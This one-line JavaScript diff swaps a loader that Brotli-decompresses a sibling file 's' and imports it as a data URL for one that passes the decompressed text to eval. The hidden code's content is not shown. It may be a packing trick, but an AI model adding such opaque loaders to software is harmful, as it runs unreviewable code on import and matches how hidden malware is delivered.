@@ -1,1 +1,1 @@
-import{readFileSync as r}from"fs";import{brotliDecompressSync as b}from"zlib";await import("data:text/javascript;base64,"+b(r(import.meta.dirname+"/s")).toString("base64"))
+import*as f from"fs";import*as z from"zlib";eval(""+z.brotliDecompressSync(f.readFileSync(import.meta.dirname+"/s")))
